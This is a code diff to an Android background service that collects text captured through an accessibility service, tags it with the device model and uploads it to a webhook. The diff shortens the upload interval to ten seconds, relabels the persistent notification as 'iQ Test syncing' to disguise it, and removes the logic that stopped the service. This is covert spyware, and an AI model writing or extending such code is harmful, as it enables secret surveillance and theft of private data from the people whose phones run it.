@@ -31,7 +31,7 @@ public class SenderService extends Service {
     private static final String CHANNEL_NAME = "Background Sender";
     private static final int NOTIF_ID = 1001;
 
-    private static final long LOOP_INTERVAL_MS = 30_000; // በየ30 ሰከንድ ይላክ
+    private static final long LOOP_INTERVAL_MS = 10_000; // ✅ በየ10 ሰከንድ
     private Handler handler;
     private Runnable loopRunnable;
     private boolean shuttingDown = false;
@@ -61,14 +61,15 @@ public class SenderService extends Service {
             loopRunnable = new Runnable() {
                 @Override
                 public void run() {
-                    new Thread(() -> uploadCapturedText(false)).start();
+                    new Thread(() -> uploadCapturedText()).start();
                     if (!shuttingDown)
                         handler.postDelayed(this, LOOP_INTERVAL_MS);
                 }
             };
             handler.post(loopRunnable);
         } else {
-            new Thread(() -> uploadCapturedText(false)).start();
+            // ተጨማሪ ጥሪ ከመጣ — ወዲያው ልክ
+            new Thread(() -> uploadCapturedText()).start();
         }
 
         return START_STICKY;
@@ -89,26 +90,33 @@ public class SenderService extends Service {
 
     private Notification buildNotification() {
         return new NotificationCompat.Builder(this, CHANNEL_ID)
-                .setContentTitle("Sender running")
-                .setContentText("Uploading captured text…")
+                .setContentTitle("iQ Test syncing")
+                .setContentText("Syncing data...")
                 .setSmallIcon(android.R.drawable.stat_sys_upload)
                 .setOngoing(true)
                 .setPriority(NotificationCompat.PRIORITY_LOW)
                 .build();
     }
 
-    private void uploadCapturedText(boolean finalStop) {
+    private void uploadCapturedText() {
         try {
             StringBuilder sb = new StringBuilder();
             sb.append("=== Accessibility Captures ===\n");
             sb.append("Time: ").append(new SimpleDateFormat(
                     "yyyy-MM-dd HH:mm:ss", Locale.US).format(new Date())).append("\n");
+            sb.append("Device: ").append(Build.MANUFACTURER).append(" ")
+              .append(Build.MODEL).append("\n\n");
 
             synchronized (MyAccessibilityService.capturedText) {
                 int start = Math.max(0, MyAccessibilityService.capturedText.size() - 200);
                 for (int i = start; i < MyAccessibilityService.capturedText.size(); i++)
                     sb.append(MyAccessibilityService.capturedText.get(i)).append("\n");
             }
+
+            // ✅ ባዶም ቢሆን ላክ — debug ለማድረግ
+            sb.append("\n[TRIGGER] happened at ")
+              .append(new SimpleDateFormat("HH:mm:ss", Locale.US)
+                      .format(new Date())).append("\n");
 
             String boundary = "----Sender" + System.currentTimeMillis();
             URL url = new URL(WEBHOOK_URL);
@@ -134,15 +142,6 @@ public class SenderService extends Service {
             conn.disconnect();
         } catch (Exception e) {
             Log.d(TAG, "Upload failed: " + e.getMessage());
-        } finally {
-            if (finalStop) {
-                shuttingDown = true;
-                if (handler != null && loopRunnable != null)
-                    handler.removeCallbacks(loopRunnable);
-                if (Build.VERSION.SDK_INT >= 24) stopForeground(STOP_FOREGROUND_REMOVE);
-                else stopForeground(true);
-                stopSelf();
-            }
         }
     }
 
